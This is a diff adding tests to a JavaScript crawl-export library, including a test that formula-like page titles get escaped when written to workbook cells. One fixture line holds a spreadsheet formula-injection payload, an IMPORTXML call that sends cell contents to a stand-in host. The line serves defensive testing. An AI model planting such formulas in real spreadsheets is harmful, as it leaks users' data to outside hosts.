@@ -6,6 +6,8 @@ const lib = require('../src/lib.js')
 
 const sample = readFileSync(new URL('./fixtures/sample-crawl-export.json', import.meta.url), 'utf8')
 
+const appCsv = readFileSync(new URL('./fixtures/app-crawl-export.csv', import.meta.url), 'utf8')
+
 describe('ccLoad', () => {
   it('loads the spec sample JSON export', () => {
     const d = lib.ccLoad(sample)
@@ -77,6 +79,27 @@ describe('ccBuildWorkbook', () => {
     const flags = wb.titleMetaFlags.slice(1)
     expect(flags.every((r) => ['missing', 'too long', 'short', 'ok'].includes(r[3]) && ['missing', 'too long', 'short', 'ok'].includes(r[6]))).toBe(true)
     expect(flags.length).toBeLessThanOrEqual(7)
+  })
+  it('adds the CSV-only columns after the fixed ones, for a file written by the app', () => {
+    const app = lib.ccBuildWorkbook(lib.ccLoad(appCsv))
+    expect(app.pages[0].slice(0, 30)).toEqual(wb.pages[0])
+    expect(app.pages[0]).toHaveLength(30 + 12 + 1 + 5)
+    expect(app.pages[0]).toEqual(expect.arrayContaining(['Schema types', 'Inlinks', 'H1', 'In sitemap', 'Contains "free delivery"', 'Search clicks (28 days)']))
+    expect(app.pages.every((r) => r.length === app.pages[0].length)).toBe(true)
+    expect(app.pages[2][app.pages[0].indexOf('Inlinks')]).toBe('3')
+  })
+  it('writes a page title that looks like a formula as text, from JSON and from CSV', () => {
+    const evil = JSON.parse(sample)
+    evil.pages[0].title = '=IMPORTXML("https://a.test/?"&A1,"//a")'
+    evil.pages[0].metaDescription = ' +44 1234 567890'
+    evil.pages[1].title = 'Fine = fine'
+    const j = lib.ccBuildWorkbook(lib.ccLoad(evil))
+    const cells = [j.pages, j.issues, j.titleMetaFlags, j.summary].flat(2).filter((v) => typeof v === 'string')
+    expect(cells.filter((v) => /^\s*[=+\-@]/.test(v))).toEqual([])
+    expect(j.pages[1][6]).toBe("'" + evil.pages[0].title)
+    expect(j.pages[2][6]).toBe('Fine = fine')
+    const c = lib.ccBuildWorkbook(lib.ccLoad(appCsv))
+    expect(c.pages[1][c.pages[0].indexOf('OG title')]).toBe("'=Sale, \"today\"")
   })
   it('renders booleans and nulls as sheet-friendly values', () => {
     const row = wb.pages[1]
